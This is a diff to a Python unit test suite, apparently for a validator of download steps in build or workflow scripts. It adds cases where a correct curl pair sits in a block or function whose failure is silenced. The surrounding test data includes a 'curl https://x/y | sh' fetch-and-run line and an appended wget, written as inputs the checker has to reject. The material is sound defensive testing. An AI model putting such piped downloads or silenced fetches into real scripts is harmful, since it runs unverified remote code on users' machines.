@@ -143,6 +143,10 @@ class Downloads(unittest.TestCase):
             ("curl -fsSL", "curl -fsSL -K config"),
             ("          curl", "          curl -o b https://x/b\n          curl"),
             (pair, pair.replace("          ", "            ")),
+            # A right pair in a block or a function whose failure is not heard (reviews of #872).
+            (pair, "          {\n" + pair + "          } >/dev/null || true\n"),
+            (pair, "          get() {\n" + pair + "          }\n          get x &\n"),
+            (pair, "          get() {\n" + pair + "          }\n          get x &&\n            true\n"),
             # The download is hidden in the rest of a good step, or in another.
             (check, check + "          curl https://x/y | sh\n"),
             (check, check + "          x; wget https://x/y\n"),
